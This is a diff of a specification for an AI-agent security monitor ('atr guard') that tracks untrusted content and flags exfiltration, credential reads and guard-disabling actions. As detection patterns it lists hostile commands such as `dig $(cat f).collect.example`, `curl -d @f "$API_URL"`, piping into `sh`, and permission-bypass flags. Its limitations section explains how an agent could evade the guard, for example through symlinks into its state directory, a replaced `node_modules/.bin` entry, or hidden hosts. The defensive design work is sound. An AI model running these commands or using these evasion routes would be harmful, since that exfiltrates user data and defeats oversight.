@@ -78,7 +78,7 @@ MUST NOT set `user` on content the user did not type: the destinations in a
 
 ### 3.1 Claude Code hook mapping
 
-`atr guard` builds events from three hook events:
+`atr guard` builds events from four hook events:
 
 | Hook event | Event type | `provenance` | `eventId` | `parentEventId` |
 |------------|------------|--------------|-----------|-----------------|
@@ -93,6 +93,13 @@ MUST NOT set `user` on content the user did not type: the destinations in a
 The guard never holds back a user's own prompt. On `UserPromptSubmit` it
 prints its findings under `atr_*` keys and no `decision`, whether blocking is
 on or off.
+
+**Facts-only processes.** A guard process started with `--facts-only` records
+the event's facts and evaluates flow rules, runs no pattern rule and always
+answers `allow`. `atr init` writes the `UserPromptSubmit`, `PostToolUse` and
+`PostToolUseFailure` entries this way (§10), so registering them does not make
+the pattern rules start judging prompts and tool output. `PreToolUse` is the
+one event on which a call can still be held back, and it is unchanged.
 
 ## 4. Correlation key
 
@@ -124,17 +131,25 @@ Session facts are **derived facts only**. A facts document MUST NOT contain a
 prompt, a command, a path, a URL, a tool's output or a tool's description. It
 contains classes, canonical hosts and addresses the user named, hashes,
 counters and timestamps. The reference implementation's document, schema
-version 2:
+version 3:
 
 | Fact | Content |
 |------|---------|
 | `userDestinations` | Canonical hosts and email addresses found in user prompts (§5.3). |
-| `userTerms` | What the user's prompts named: a per-session random key and keyed hashes of normalized word runs (§5.6). |
-| `taints` | One mark per ingestion of untrusted content: hash of the event id, provenance class, tool class, timestamp, position in the session (§5.2). |
+| `userTerms` | What the user's prompts named: a per-session random key and a Bloom filter of the keyed, normalized word runs (§5.6). |
+| `taints` | One mark per ingestion of untrusted content: hash of the event id, provenance class, tool class, timestamp, position in the session (§5.2). At most 256; the newest mark of each provenance is never dropped. |
 | `sensitiveReads` | Per class of sensitive resource: first and last read (time and position), count (§5.5). |
-| `toolDescriptions` | Per tool name: hash of the description first seen and last seen, and how many times it changed. |
+| `toolDescriptions` | Per hash of a tool name: hash of the description first seen and last seen, and how many times it changed. At most 512 tools; a tool past the cap is counted and not recorded. |
+| `writtenAfterTaint` | Hashes of the names (last path segment) of files a call wrote after untrusted content entered the session (§5.4). At most 256. |
 | `pendingDecisions` | Decisions whose tool call has not yet been seen to run (§6.2). |
-| `counters` | Events recorded, by type; user prompts; flow evaluations and matches; taint marks and user-term hashes dropped to a cap. |
+| `counters` | Events recorded, by type; user prompts; flow evaluations and matches; changes to a git remote; and what was refused at a cap: taint marks, word forms, user destinations, tool descriptions, written file names. |
+
+**Who can fill what.** `userDestinations` and `userTerms` are written only from
+events whose provenance is `user`, and no size limit removes anything from
+them. A user destination past its cap (512 hosts, 256 addresses) is refused
+and counted, not exchanged for an older one. Tool descriptions and taint marks
+are what a tool server can produce in number, and they are what is given up
+when room is needed (§5.1).
 
 The one fact that is close to content is `userDestinations`: a host or an
 address the user typed. It is stored canonical and without its path, query or
@@ -158,30 +173,58 @@ for a host that lives as long as its sessions.
   `sessions` under `ATR_HOME`). The directory is created 0700, files 0600.
 - A write goes to a temporary file in the same directory and is renamed over
   the old one.
-- Writers are serialised by a lock file created with `O_EXCL`. A lock older
-  than 10 seconds is taken to be abandoned. A writer that cannot get the lock
-  in 2 seconds fails with `lock_timeout`; it does not write without the lock.
-- A file that does not parse, or is not schema version 2, is renamed aside and
-  read as empty. Nothing is thrown.
+  A directory that exists with wider permissions is narrowed to 0700.
+- Writers are serialised by a lock file created with `O_EXCL` that holds its
+  owner's process id. A lock whose owner is no longer running, or that names
+  no owner and is older than 10 seconds, is taken over by renaming it away,
+  which one contender can do. A writer that cannot get the lock in 2 seconds
+  fails with `blocked`; it does not write without the lock.
+- A file that does not parse is renamed aside, under the lock, and read as
+  empty. Nothing is thrown. A file of schema version 1 or 2 is migrated: its
+  taints, sensitive reads, user destinations and counters are kept, and its
+  word record, which was stored differently, is marked `migrated` (§5.6).
 - A session not updated for 7 days is removed, as are the oldest beyond 2000
-  sessions. A file is held under 256 KiB by dropping the oldest taint marks,
-  and the number dropped is counted.
+  sessions.
+- A document is bounded by its own caps, and the file limit (4 MiB by default)
+  is above that bound. Under a smaller limit, what is given up is, in order:
+  tool descriptions, the oldest taint marks (never the newest of a
+  provenance), pending decisions. User destinations and the word record are
+  never trimmed; a document that still does not fit is a store error.
+
+The store fails in two ways that are reported apart (§7.4): `io`, when it is
+not there or cannot be created, and `blocked`, when it is there and held shut
+(the lock stayed held for the whole timeout, the facts path is a directory,
+permission is refused). An agent that wants the guard to forget can cause each
+`blocked` condition with one command.
 
 ### 5.2 Which content is untrusted
 
 | Provenance | Counted as untrusted | Reason |
 |------------|----------------------|--------|
-| `web` | always | Anyone can publish a page. |
-| `tool_description` | always | A tool's definition is written by its server. |
+| `web` | always, whether the fetch succeeded or failed | Anyone can publish a page, and an error page is a page. |
 | `memory` | always | What was stored may have been planted in an earlier session. |
-| `agent_message` | always | Another agent may itself have been steered. |
-| `tool_response` | from an MCP tool; from a shell command that reached a host other than this machine | An MCP server answers with third parties' data: issues, mail, documents. A local command's output is the user's own machine speaking. |
-| `file` | only a file outside the workspace, and only when the workspace is known | See below. |
+| `agent_message` | always | Another agent may itself have been steered. The result of a subagent tool (`Task`, `Agent`) is one. |
+| `tool_response` | from an MCP tool or an MCP resource read; from a shell command only as the next table says | An MCP server answers with third parties' data: issues, mail, documents. |
+| `file` | a file, or a search (`Grep`, `Glob`, `LS`), outside the workspace, and only when the workspace is known | See below. System directories (`/usr`, `/etc`, `/opt`, ...) do not count. |
+| `tool_description` | never | A description is a definition, not content the model was handed to read. Its hash is recorded so that a change can be seen (`tool_description.changed_since_first_seen`); it marks nothing. |
 | `user`, `system` | never | |
 
 When a tool event has no stated provenance, it is inferred from the tool's
 class: `web` for a fetch or search tool, `file` for a file-reading tool,
 `tool_response` for the rest.
+
+**Shell output.** Most commands print what the user's own machine and project
+say. A command's output is untrusted only when the command went and got text a
+third party wrote:
+
+| Command | Marks the session as |
+|---------|----------------------|
+| An HTTP client or remote shell that reached a host other than this machine (`curl`, `wget`, HTTPie, `ssh`, `scp`, `rsync`, `nc`, ...), or whose host is hidden | `web` |
+| `gh` or `glab` reading what people wrote: an issue, a pull request, comments, a release, a gist, a repository page, a raw API read | `web` |
+| `git clone`; `git fetch`, `pull` or `ls-remote` given a URL | `web` |
+| A command that prints a file from outside the workspace (`cat`, `head`, `tail`, `grep`, `sed`, `awk`, `jq`, ...) | `file` |
+| A command the reader could not read to the end (§5.4) | `web` |
+| Package installs (`npm install`, `pip install`, `npx <tool>`), compilers, test runners, local tools, `git fetch` or `pull` from a remote the workspace already has, DNS lookups, a write to a forge (`gh pr create`) | nothing |
 
 A tool whose class the engine does not know is trusted by default. A host whose
 own tools return third parties' data (mail, calendar, tickets, documents) and
@@ -216,9 +259,48 @@ such a host is read.
 | any other tool | Arguments under the keys tools use for a destination (`url`, `uri`, `endpoint`, `webhook`, `to`, `recipient`, `recipients`, `cc`, `bcc`, `host`, `server`, `target`, `destination`, ...), and any string argument that is a URL from end to end. Free text is not scanned for links. |
 
 The shell reader resolves, before it looks for a destination: quoting
-(`cu"rl"`), variables assigned earlier in the same command string
-(`U=https://x; curl $U`), and the commands inside `$( )`, backticks,
-`sh -c '...'` and `eval`.
+(`cu"rl"`, and ANSI-C `$'\x68ttps://...'`), variables assigned earlier in the
+same command string (`U=https://x; curl $U`), `${V:-default}`, and the
+commands inside `$( )`, backticks, `sh -c '...'`, `eval`, a here-document or
+here-string fed to a shell, `watch`, `script -c`, `su -c`, `find -exec`, the
+remote command of `ssh host command`, and behind the wrappers `sudo`, `env`,
+`nohup`, `time`, `timeout`, `nice`, `xargs` and `busybox`. A here-document fed
+to an interpreter is scanned for URLs like inline code.
+
+It also reads where a program was told to go by something other than its
+arguments: `git -c remote.x.url=...` and `url.<base>.insteadOf`, the
+`GIT_CONFIG_*` and `GIT_SSH_COMMAND` variables, `npm config set registry`,
+`--registry`, `NPM_CONFIG_REGISTRY` and `TWINE_REPOSITORY_URL`. A name
+assembled at run time keeps its static suffix as the host
+(`dig $(cat f).collect.example` is `collect.example`, carrying data), and any
+option value of `curl` or `wget` assembled at run time makes the call carry
+data.
+
+**Limits of the reader, and what happens at them.** A command is read up to
+262,144 characters, 2,000 simple commands and eight levels of nesting; a tool
+call's arguments up to 500 values and six levels, with a string that holds
+JSON read as JSON. A command or an argument tree past a limit is not read as
+if the rest were empty: the call gets a destination of kind `unparsed`. So
+does a call whose destination is somewhere this reader does not follow:
+
+- a script piped into a shell or an interpreter (`... | sh`, `... | python3`);
+- arguments that reach a network program through `xargs`, `curl -K`, `wget -i`;
+- a command run inside a container (`docker run`, `docker exec`, `compose`);
+- `git` under `GIT_CONFIG_*` or `GIT_SSH_COMMAND`, and, when the host supplies
+  the workspace's remotes (`gitRemotes` in the flow context; `atr guard` reads
+  them from `.git/config` in the working directory and runs nothing), a push
+  to a remote name the workspace does not have;
+- a call that runs a file a call wrote after untrusted content entered the
+  session: the script itself (`sh run.sh`, `./run.sh`, `python tools/x.py`),
+  or the file a build or package tool reads (`Makefile` for `make`,
+  `package.json` and `.npmrc` for `npm`, `pnpm`, `yarn` and `bun`,
+  `pyproject.toml` and `setup.py` for `pip`, `Dockerfile` for `docker build`,
+  and the like). Names are compared as hashes of the last path segment, so a
+  file written in one directory and run in another matches.
+
+An ordinary long command is inside the limits: a 300-line here-document, a
+`jq` filter of several thousand characters and a commit message of 25,000
+characters are read whole and yield no `unparsed` destination.
 
 **Canonical form.** Hosts are parsed by the WHATWG URL parser: lower case, IDNA
 to ASCII, default port removed, userinfo discarded
@@ -234,9 +316,17 @@ resolved (`0x7f.1`, `2130706433`).
 | `data` | An upload, a request body, a message, a push, a publish, or a URL or header assembled at run time. |
 
 **Kinds.** `host`, `email`, `git_remote` (a remote named in the workspace's git
-configuration, whose URL the call does not show), `account`, `handle`, and
-`opaque` (a destination the arguments hide behind an unresolved variable or a
-command substitution).
+configuration, whose URL the call does not show), `account`, `handle`,
+`unparsed` and `opaque`.
+
+`unparsed` is a destination the reader knows it did not read: the cases
+listed above. It always carries `data`, no allow set exempts it, nothing the
+user typed names it, and a rule counts it unless the rule's `kinds` leaves it
+out. `opaque` is a destination the arguments hide behind an unresolved
+variable or a command substitution (`curl "$API_URL"`). It carries what the
+command would carry to a visible host: `none` for a plain fetch, `data` for an
+upload. A rule counts it only with `include_opaque: true`, and then by the
+same `carries` levels as any other.
 
 **Principals that are not network locations.** A call can send value or data
 to someone without naming a host: a bank account, a chat user, a channel, a
@@ -282,19 +372,53 @@ Sensitive classes: `ssh_key`, `cloud_credential`, `env_file`, `token_store`,
 `browser_profile`, `keychain`, `crypto_wallet`, `system_credential`,
 `shell_history`, `process_env`.
 
+A sensitive read is recorded from the tool result, and only when the call
+succeeded: a call that was refused or failed read nothing. `printenv NAME`
+counts only when the name says it is a secret (`TOKEN`, `SECRET`, `KEY`,
+`PASSWORD`, ...); `printenv` with no argument, a bare `env` and `export -p`
+print the whole environment and count.
+
 Persistence classes: `agent_instructions` (CLAUDE.md, AGENTS.md, .cursorrules,
 command, skill and memory folders), `agent_config` (agent settings files),
 `hooks`, `mcp_config`, `shell_rc`, `scheduler` (crontab, launch agents,
-systemd units), `ssh_access`.
+systemd units), `ssh_access`, `git_remote_config` (a write to `.git/config`,
+`git remote add` or `set-url`, `git config remote.*.url` or
+`url.*.insteadOf`), and `agent_launch` (starting another coding agent from the
+shell: `claude`, `codex`, `gemini`, `aider` and the like, directly or through
+`npx`, `pnpx`, `bunx` or `yarn dlx`). The last is not a file. It is in this
+list because it has the same consequence: the agent that is started knows
+nothing of this session's facts, so what untrusted content asked for would run
+unobserved. It is an `ask` (ATR-2026-98003), not a guard-off event, because
+starting an agent is also ordinary work; started with a flag that drops its
+permission checks, it is a guard-off event as well.
 
-A call **disables a guard** when it writes a setting that turns off hooks,
-bypasses permission prompts, allows every tool, disables a sandbox or
-auto-approves tools into an agent's configuration file; removes the guard's
-own hook entry; deletes that configuration; starts an agent CLI with
-permission checks bypassed; redirects git hooks; switches ATR's blocking off;
-writes or deletes under ATR's own state directory (`~/.atr`); or disables an
-operating-system protection. The same setting written to a file
-that is not configuration is prose and does not count.
+A call **disables a guard** when it does one of these. Each has a reason code,
+reported as `guard_off:<reason>`.
+
+- In an agent's configuration file: writes a setting that turns off hooks,
+  bypasses permission prompts, allows every tool, disables a sandbox or
+  auto-approves tools; leaves a hook list empty; sets an `ATR_*` variable in
+  the host's `env`.
+- To such a file: deletes it; writes it whole without the guard's hook in it;
+  removes the guard's hook entry; replaces or edits it in a way that does not
+  show the result (a copy or move over it, `sed -i`, `jq ... > tmp && mv`),
+  because what the file says afterwards cannot be read.
+- To the guard itself: any command that touches the guard's state directory
+  other than to read it (move, `chmod`, delete, write, a glob that can match
+  it, a `cd` into it, inline code that names it); replacing the guard's
+  program, or the `node_modules/.bin/agent-threat-rules` entry an `npx` hook
+  would run; uninstalling the package; `ATR_*` variables that switch the guard
+  off or move its state.
+- By starting another agent: an agent CLI given a flag that drops its own
+  permission checks (`--dangerously-skip-permissions`,
+  `--permission-mode bypassPermissions`, `--allowedTools`, `--full-auto`, and
+  their `=` forms).
+- Redirecting git hooks, or disabling an operating-system protection.
+
+The state directory is `~/.atr` and, under `atr guard`, the directories the
+guard was started with (`--session-dir`, `ATR_SESSION_DIR`, `ATR_HOME`). The
+same setting written to a file that is not configuration is prose and does
+not count.
 
 ### 5.6 What the user named
 
@@ -303,44 +427,64 @@ else a user can name (a file, a person, a channel, an account, an order
 number) is compared through `userTerms`.
 
 On each event with `provenance: user`, the prompt is cut into words and every
-run of one to four consecutive words is recorded as a truncated HMAC-SHA-256
-(32 bits) under a random 128-bit key drawn for the session. The prompt is not
-stored.
+run of one to four consecutive words is added to a Bloom filter under a random
+128-bit key drawn for the session. The prompt is not stored. This record
+answers for accounts, handles and targets. It is never asked about a host, an
+address or a git remote: those are named only through §5.3.
 
 Normalization, identical when recording and when asking:
 
 - Unicode NFKC, lower case, split on whitespace;
 - punctuation trimmed from both ends of a word, a trailing possessive dropped;
-- two forms of each run: the words joined by one space, and the compact form
-  with everything but letters and digits removed, so `blue-sparrow`,
-  `Blue Sparrow` and `BlueSparrow` agree;
+- every run is recorded with its words joined by one space;
+- a run that holds a digit is also recorded in compact form, with everything
+  but letters and digits removed, so `INV 2031`, `INV-2031` and `inv2031`
+  agree. A run without a digit has no compact form: folding plain words would
+  let two words the user wrote apart stand for a name the user never wrote;
 - for a run of five to eight short alphanumeric words with a digit among
   them, the compact form only, so an account number typed in groups agrees
-  with the same number typed without spaces.
+  with the same number typed without spaces;
+- text in a script written without spaces (Han, kana, Hangul, Thai) is also
+  recorded as runs of two to six characters, so a name inside a sentence can
+  be found.
 
 `namedByUser(facts, value)` cuts the value the same way. A value of up to
-four words is named when that run is recorded, spaced or compact. A longer
-value is named when its compact form is recorded, or when every run of four
+four words is named when that run is recorded; a value that holds a digit,
+also when its compact form is. A longer value is named when every run of four
 of its words is. For a target (§5.7), a path is also named when its last
 segment is, a URL when its host is (§5.3), and an address when it is.
 
-**The cap, and which way it fails.** A session keeps at most 16,384 hashes,
-earliest first; a file trimmed to its size cap loses the latest half. What
-does not fit is counted in `counters.userTermsDropped`. Once that counter is
-above zero the record is incomplete, and the predicates treat a value they
-cannot find as **named**: they stop firing on accounts, handles and targets
-for that session. The other direction would hold the user's own words against
-them for the rest of a long session. The cost is a session whose prompts add
-up to a few thousand words losing these checks; the cap is reached only
-through user prompts, not through anything a tool returns. Host and address
-checks do not depend on this record and are unaffected.
+**The filter and its error.** Slices of 2^18 bits, seven probes per form from
+one HMAC-SHA-256, a new slice when the current one holds 24,000 forms, at most
+64 slices. A slice is 32 KiB. A form the user never wrote is reported as named
+with probability at most 0.53% for each slice in use; a lookup asks one form,
+or two for a value that holds a digit. Prompts adding up to about 20,000
+characters use one slice. A single 200,000-character prompt uses up to about
+fifteen when no word in it repeats (8%), and fewer in prose and logs, where
+words repeat. A form the user did write is never reported as not named.
+
+**When the record is incomplete, and which way it fails.** Three cases: the 64
+slices are full (about 1.5 million forms); one prompt is longer than what is
+read of it (500,000 characters, or 250,000 characters of unspaced script); or
+the facts were written by schema version 1 or 2. In each the predicates treat
+a value they cannot find as **named**, and stop firing on accounts, handles
+and targets for that session. The other direction would hold the user's own
+words against them for the rest of the session.
+
+Only events of provenance `user` reach this record. No tool output, tool
+description, web page or store limit adds to it, removes from it or makes it
+incomplete; an attacker would have to make the user paste half a million
+characters. The state is reported with every flow evaluation as `namedRecord`
+(`state`: `complete` or `degraded`; `reason`: `saturated` or `migrated`;
+`falseNamedBound`; `slices`), so a measurement can set degraded sessions
+apart. Host and address checks do not depend on this record.
 
 **Privacy.** This keeps prompt text off the disk. It is not secrecy. The key
-is stored beside the hashes it keys, so whoever holds the facts file can test
+is stored beside the filter it keys, so whoever holds the facts file can test
 any guess ("did the user name alice?") with one HMAC. A low-entropy value is
 not protected from a reader of the file. The per-session key does mean that
-the same word hashes differently in every session, so two facts files cannot
-be joined on their hashes, and a table computed in advance is useless.
+the same word sets different bits in every session, so two facts files cannot
+be joined, and a table computed in advance is useless.
 
 ### 5.7 Effects and targets
 
@@ -359,12 +503,21 @@ credential). The first source that answers decides:
 3. the words of the tool's name (for an MCP tool, the part after the server
    prefix) against a table of verbs and nouns. A name that starts with a read
    verb (`get`, `list`, `search`, `check`, ...) has no effect whatever follows.
+   A verb with one meaning counts wherever it stands (`delete`, `purge`,
+   `revoke`, `pay`, `refund`, `invite`, `grant`). A verb that is also an
+   everyday word (`remove`, `clear`, `drop`, `transfer`, `subscribe`,
+   `promote`, `order`, `book`) counts only as the first word of the name, and
+   not when the noun beside it says the thing is not money, not access and
+   not something lost: `remove_background`, `clear_filter`, `transfer_file`,
+   `subscribe_events`, `order_history` have no effect class.
 
 The built-in file, fetch and search tools have no effect class. For a shell
 command one case is read: a service CLI (`gh`, `glab`, `aws`, `gcloud`, `az`,
 `kubectl`, `helm`, `terraform`, `heroku`, `vercel`, `netlify`, `flyctl`,
-`doctl`, `npm`) whose first words hold an effect verb. Local commands,
-including `rm`, are not judged.
+`doctl`, `npm`) whose subcommand words hold an effect verb. Option values and
+free text are not words of the command (`gh pr create --title "Add payment
+page"` has no effect class), and a read subcommand (`list`, `view`, `ls`) has
+none whatever follows it. Local commands, including `rm`, are not judged.
 
 **Targets.** What the call acts on: the identifier-like values among its
 arguments. A string of at most 200 characters, or a list of them, is a target
@@ -485,7 +638,7 @@ key, the predicate's name, whose value is a map of parameters or `true`.
 |-----------|-----------|------------|
 | `session.tainted` | Untrusted content entered the session before this event. | `by`: provenance classes that count (default: all). `within_events`, `within_minutes`: only marks that recent. |
 | `session.read_sensitive` | A sensitive resource was read earlier in the session or by this call. | `classes` (default: all). `within_events`, `within_minutes`. |
-| `event.destinations.any_not_in` | The call names a destination that is not in the set. | `set`: `session.user_destinations` (the only value). `allow`: named exemptions `loopback`, `package_registries`, `workspace_git_remote`. `allow_hosts`: hosts exempted with their subdomains. `match`: `registrable_domain` (default) or `host`. `carries`: levels that count (default `[data]`). `min_query_length`: a `query` destination also counts at this length. `include_opaque`: count a hidden destination (default false). `kinds`: kinds of destination that count (default: all but `opaque`). |
+| `event.destinations.any_not_in` | The call names a destination that is not in the set. | `set`: `session.user_destinations` (the only value). `allow`: named exemptions `loopback`, `package_registries`, `workspace_git_remote`. `allow_hosts`: hosts exempted with their subdomains. `match`: `registrable_domain` (default) or `host`. `carries`: levels that count (default `[data]`). `min_query_length`: a `query` destination also counts at this length. `include_opaque`: count a hidden destination, by the same `carries` levels (default false). `kinds`: kinds of destination that count (default: all; `opaque` also needs `include_opaque`). |
 | `event.writes_persistence` | The call writes to a persistent location. | `classes` (default: all). |
 | `event.effect.in` | The call has an effect in one of the listed classes (§5.7). | `classes` (required): `destructive`, `financial`, `access`. |
 | `event.targets.any_not_named_by_user` | The call has at least one target, and one of them was named in no user prompt (§5.6, §5.7). A call with no target does not hold. | none |
@@ -494,6 +647,13 @@ key, the predicate's name, whose value is a map of parameters or `true`.
 
 An unknown predicate or parameter is a validation error. An engine MUST NOT
 evaluate a flow rule that fails validation.
+
+**The allow sets are narrower than their names.** `package_registries`
+exempts a registry host for what is fetched from it; a call that carries
+`data` to one (a publish, an upload) counts. `workspace_git_remote` exempts a
+remote name only while no call in the session has changed a remote
+(`git_remote_config`, §5.5): after that a name says nothing about where a push
+goes. No allow set exempts an `unparsed` destination, an account or a handle.
 
 ### 7.3 Evaluation
 
@@ -515,6 +675,14 @@ Flow rules are not evaluated by the engine's synchronous text path
 `evaluateWithVerdict()` and `evaluateFlowWithStore()` when a store is
 configured, and by `evaluateFlow(event, facts)` against facts the caller holds.
 
+`explainFlow(rules, event, facts)` (and `ATREngine.explainFlow(event, facts)`)
+is the read-only account of an evaluation, for measurement and debugging. For
+every flow rule it returns whether the rule looks at this event type
+(`applies`), its verdict (`matched`), the decision it declares, and every one
+of its predicates with its truth and the kinds of fact behind it, evaluated
+whether or not the rule matched. It reads no store, appends to no log and
+does not change the facts it is given.
+
 ### 7.4 When flow rules are not evaluated
 
 An engine MUST NOT fire a flow rule it could not evaluate, MUST NOT fail the
@@ -526,16 +694,38 @@ evaluation of other rules because of it, and MUST report why:
 | `no_flow_rules` | The engine holds no flow rule its lane admits. A library host's facts are still recorded when a store is configured (`recordWithoutRules`, default true); `atr guard` records nothing. |
 | `no_store` | No session fact store is configured. |
 | `no_correlation_key` | The event carries no correlation key and no session id. |
-| `store_error` | The store could not be read or written. A reason code follows: `lock_timeout`, `io`, `invalid_key`. |
+| `store_error` | The store is not there, cannot be created, or was given a key it cannot use. A reason code follows: `io`, `invalid_key`. |
+| `store_blocked` | The store is there and held shut: its lock stayed held for the whole timeout, the facts path is a directory, or permission is refused (§5.1). Reason code `blocked`. |
 
-`atr guard` prints the status as `atr_flow` in its output for every event.
+`atr guard` prints the status as `atr_flow` in its output when a flow rule is
+loaded for its lane. With none loaded the key is absent, and the guard's
+output is what it was before this method existed.
 
-**Failing open.** `store_error` means flow rules did not look at the event.
-`atr guard` treats it as a guard error and applies its existing error policy:
-the tool call is allowed by default, and denied under `--fail-open false`. A
-corrupted facts file is not an error: it is set aside, the session starts
-empty, and the guard says so on stderr. In both cases pattern rules are
-evaluated as usual.
+**Whether facts are recorded** does not depend on which rules one hook
+process loaded. Each hook event is a process with its own flags, and they
+must agree: a prompt hook that records nothing leaves every later destination
+unnamed, and a tool hook that records nothing leaves the session unmarked.
+`atr guard` records when `--session-facts` or `ATR_SESSION_FACTS=on` is set,
+or when the session directory holds the marker a guard process with flow rules
+loaded leaves there on its first run. `--no-session-facts` or
+`ATR_SESSION_FACTS=off` turns the layer off.
+
+**Failing open, and where it does not.** Flow rules did not look at an event
+whose status is `store_error` or `store_blocked`. `atr guard` then does this:
+
+| Guard setting | `store_error` | `store_blocked` |
+|---------------|---------------|-----------------|
+| default (advisory, fail-open) | reported; the call goes on | reported; the call goes on |
+| `--blocking` | reported; the call goes on | on a tool call the guard answers `ask` |
+| `--fail-open false` | `deny` | `deny` |
+
+So by default a store that cannot be used switches flow rules off for that
+event and says so, and nothing more. That is the fail-open default, stated
+plainly: an operator who wants a held-shut store to stop a call runs the guard
+with `--blocking`, and one who wants any guard error to stop a call runs it
+with `--fail-open false`. A corrupted facts file is not an error: it is set
+aside, the session starts empty, and the guard says so on stderr. In every
+case pattern rules are evaluated as usual.
 
 ### 7.5 Engines without the flow method
 
@@ -566,8 +756,11 @@ test_cases:
 
 A step has exactly one key: `user_prompt` (a string), or `tool_call`,
 `tool_response` or `tool_description` (a map with `tool_name` and, as needed,
-`tool_args`, `provenance`, `description`). The steps before the last are
-folded into session facts; the last is evaluated. A case may set `workspace`
+`tool_args`, `provenance`, `description`). A step of any other shape, or with
+a key not listed here, is an error and `atr test` stops on it: a mistyped key
+would otherwise drop the step, and a true negative would pass for that
+reason. The steps before the last are folded into session facts; the last is
+evaluated. A `tool_response` step stands for a call that succeeded. A case may set `workspace`
 (default `/workspace`), which decides whether a file path is inside it.
 
 A step carries what a call was, not what came back. The content of a web page
@@ -592,28 +785,61 @@ false positives in long sessions, and it is why the rules that depend on taint
 alone ask instead of deny.
 
 **The taint is also incomplete.** A file inside the workspace is trusted, so a
-freshly cloned repository's contents are too. The output of a local command is
-trusted, including `cat` of a file from outside the workspace. A subagent's
-result is not marked, though the web pages the subagent read are, when the
-host reports the subagent's events under the same correlation key.
+freshly cloned repository's contents are too: the `git clone` marks the
+session, and a later session in the same directory starts unmarked. Output of
+a local program that itself fetched something (a test that calls an API, a
+script that downloads) is trusted, because only the programs in §5.2 are read
+as fetching. `git fetch` and `git pull` from a remote the workspace already
+has do not mark, though what they bring in was written by others.
 
-**A hidden destination is missed.** The extractors read arguments. They do not
-see a host that is base64 or hex encoded, built by string concatenation inside
-program code, read from a file or an environment variable set outside the
-command, or resolved through a redirect, a proxy, a DNS trick or an SSH alias.
-A destination the shell reader can tell is hidden is reported as `opaque`, and
-the shipped rules do not count `opaque` destinations.
+**Content that enters without a tool event is not seen at all.** The method
+learns of content from the events a host reports. What a host puts in front
+of the model by other means is never marked: a file attached to a prompt by
+reference (an `@` mention), instruction and memory files loaded when a session
+starts, the earlier turns of a resumed session whose facts were swept or whose
+session id changed. Whether Claude Code reports any of these through a hook
+has not been checked against a running Claude Code (§11.17).
+
+**A prompt is the user's, whoever wrote its text.** Automation that puts
+third-party text into the prompt (a CI job that passes an issue body to an
+agent) makes every destination and name in that text the user's own. A host
+that builds prompts from such text has to report it with another provenance.
+The same holds for a document the user pastes.
+
+**A hidden destination is missed, or asked about without being known.** The
+extractors read arguments. They do not see a host that is built by string
+concatenation inside program code, read from a file that was already there,
+taken from an environment variable set outside the command, or resolved
+through a redirect, a proxy, a DNS trick or an SSH alias. Where the reader can
+tell that it is not seeing the destination, the call gets an `unparsed` or an
+`opaque` destination (§5.4), and ATR-2026-98001 asks on those that carry data.
+That is an ask about a destination nobody can name, so the user's prompt
+cannot settle it in advance: `curl -d @f "$API_URL"`, `... | sh`,
+`docker run`, and running a script or a package file written earlier in a
+marked session all ask, each time.
+
+**Write, then run, is followed by file name only.** A file written before the
+session was marked, a file run by a tool the table in §5.4 does not tie to it
+(a test runner loading a test the agent wrote, an import in a program that was
+already there), and a file changed by a program instead of a write the reader
+sees, are not followed. The hosts inside a written file are not read.
 
 **Not every program is read.** Cloud CLIs (`aws s3 cp`, `gsutil`, `az`),
-PowerShell cmdlets, database clients and most language package managers have
-no reader. They are covered only when a whole argument is a URL.
+PowerShell cmdlets, database clients, a shell function or alias defined in the
+command, and a socket opened from inline code with the host in pieces have no
+reader. They are covered only when a whole argument is a URL.
 
-**Exfiltration through an allowed channel is missed.** A package registry, the
-workspace's existing git remote, this machine, and any host the user named are
-exempt by design. Data pushed to the user's own repository, or sent to a host
-the user mentioned for another reason, passes. So does data placed in the path
-of a plain retrieval, or in a query string under the length threshold, or in a
-web search query.
+**Exfiltration through an allowed channel is missed.** The workspace's
+existing git remote, this machine, and any host the user named are exempt by
+design. Data pushed to the user's own repository, or sent to a host the user
+mentioned for another reason, passes. So does data placed in the path of a
+plain retrieval, in a query string under the length threshold, in a web search
+query, or in the name of a package installed from a registry.
+
+**An address under an unknown key is not seen.** An email address is a
+destination under a recipient-like or destination key, or as a whole argument
+that is a URL. Under a key this method does not know (`notify`, `owner`) it is
+free text.
 
 **A user destination is read from text.** "Post it to our team channel" names
 no host, so the post looks unrequested. Naming `gmail.com` in passing
@@ -656,9 +882,15 @@ found by the name of the argument that holds them. A recipient under `target`,
 does not fire on it. An amount, a date and a quantity are never targets: "pay
 the right account the wrong amount" is not caught.
 
-**A long session loses the word record.** Past 16,384 recorded forms (a few
-thousand words of prompts) the account, handle and target checks stop firing
-for the session (§5.6).
+**The word record can be wrong toward "named", and can be incomplete.** A
+value nobody typed is reported as named with probability up to 0.53% per
+filter slice in use (§5.6), so a session with very long prompts misses a
+small share of what the account, handle and target checks would catch. A
+prompt of more than 500,000 characters, a session past about 1.5 million
+recorded forms, and facts migrated from an earlier schema switch those checks
+off for the session; `namedRecord` in the evaluation says when. Hosts and
+addresses in a prompt are read from its first 200,000 characters only; one
+named after that is not recorded, and a call to it is asked about.
 
 **The strict retrieval rule asks often.** ATR-2026-98007 treats a plain fetch
 of an unnamed host as worth asking about. In a session that searches and reads
@@ -669,10 +901,16 @@ out and reported apart.
 reports. A host that does not report an event, a tool that acts outside the
 host's hooks, or a process that writes to the facts directory, each leaves the
 facts wrong. The facts file is protected by file permissions only; an agent
-that can write to the facts directory can erase its own taint. A write or
-delete under `~/.atr` counts as disabling a guard (§5.5), which catches the
-attempt only at the default location, only when the call names the path, and
-only in a session already marked untrusted.
+that can write to the facts directory can erase its own taint. A command that
+touches the guard's state directory counts as disabling a guard (§5.5), which
+catches the attempt only when the call names the directory or a glob that can
+match it, and only in a session already marked untrusted. Not seen: a symlink
+followed into the directory from a path that does not name it, a package that
+installs a program of the guard's name as its own `bin`, and a guard
+configuration reached through a path the classifier does not know. A hook
+entry written by an earlier `atr init` runs `npx agent-threat-rules`, which a
+`node_modules/.bin` entry in the workspace can replace, until `atr init` is
+run again (§10).
 
 **The Claude Code hook does not see tool descriptions.** The rule on changed
 tool descriptions needs a host that reports them. Under `atr guard` alone it
@@ -680,13 +918,24 @@ has nothing to compare and does not fire. "First seen" is the first definition
 reported under the correlation key, not an approval a person gave.
 
 **Failing open.** Flow rules do not fire when there is no store, no
-correlation key, a store error (unless the guard runs fail-closed), a facts
-file that was corrupted and reset, an event the host did not send, or a guard
-process that timed out. Each is reported; none blocks.
+correlation key, a store that cannot be used (§7.4 says what the guard then
+does under each setting), a facts file that was corrupted and reset, an event
+the host did not send, or a guard process that timed out. Each is reported.
+By default none blocks.
+
